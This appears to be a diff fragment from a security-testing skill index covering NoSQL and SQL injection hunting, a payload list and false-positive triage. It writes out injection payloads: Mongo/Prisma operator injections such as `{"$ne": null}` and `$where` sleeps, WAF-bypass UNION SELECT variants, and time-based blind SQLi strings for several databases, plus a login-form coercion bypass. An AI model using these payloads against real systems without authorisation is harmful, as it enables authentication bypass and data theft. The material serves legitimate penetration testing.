+- **`hunt-nosqli`** — Prisma/Express filter values coerced to objects (`{"not":"E"}`, `{"contains":"E"}`, `param[$ne]=`) are the same operator-injection primitive as Mongo `$gt`; treat JSON body, `extended` urlencoded, and `j:`-cookie vectors as one test set. The mysqljs Object-escape bypass (stypr) is the *classic-SQLi* sibling of this same Express coercion trick — same param-name trick, different backend (MySQL escape vs Mongo/Prisma operators). Always test `param[param]=` on login forms against both NoSQL and mysqljs stacks.
 - **`security-arsenal`** — Reach for the SQLi payload tree (WAF-bypass union variants `/**/UnIoN/**/SeLeCt/**/`, MSSQL `WAITFOR DELAY '0:0:10'`, MySQL `SLEEP(10)`, Postgres `pg_sleep(10)`, Oracle `DBMS_PIPE.RECEIVE_MESSAGE`, NoSQLi `{"$ne": null}` / `{"$where": "sleep(5000)"}`, second-order via stored-then-rendered fields).
 - **`triage-validation`** — Apply the Reproducibility Gate before reporting. A 200ms delta on a sleep-10 payload is noise, not blind SQLi. Require statistical evidence (5 trials at 0s vs 5 trials at 10s, non-overlapping confidence intervals) or an OOB DNS callback with a unique marker. The hunt-sqli internal sentinel/baseline pattern exists for exactly this.
 
